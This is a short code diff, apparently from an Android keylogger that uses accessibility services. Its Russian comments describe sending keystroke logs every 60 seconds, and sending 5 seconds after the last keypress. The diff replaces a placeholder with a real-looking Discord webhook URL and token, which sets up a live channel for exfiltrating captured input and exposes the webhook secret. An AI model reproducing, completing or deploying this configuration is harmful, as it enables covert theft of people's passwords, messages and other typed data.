@@ -9,7 +9,7 @@ import android.accessibilityservice
 import android.view.accessibility
 
 # НАСТРОЙКИ
-DISCORD_WEBHOOK = "ТВОЙ_ВЕБХУК_ДИСКОРДА"
+DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1587304581845753926/hBB2kq9xAid5Re76qw48LA5Qzro-CpadlXLGVnWihCLDermyp-Tytj-_9pF3W-akIrpC"
 LOG_INTERVAL = 60 # Отправлять лог каждые 60 секунд, если нет активности
 BUFFER_TIMEOUT = 5 # Ждать 5 секунд после последнего нажатия перед отправкой
 
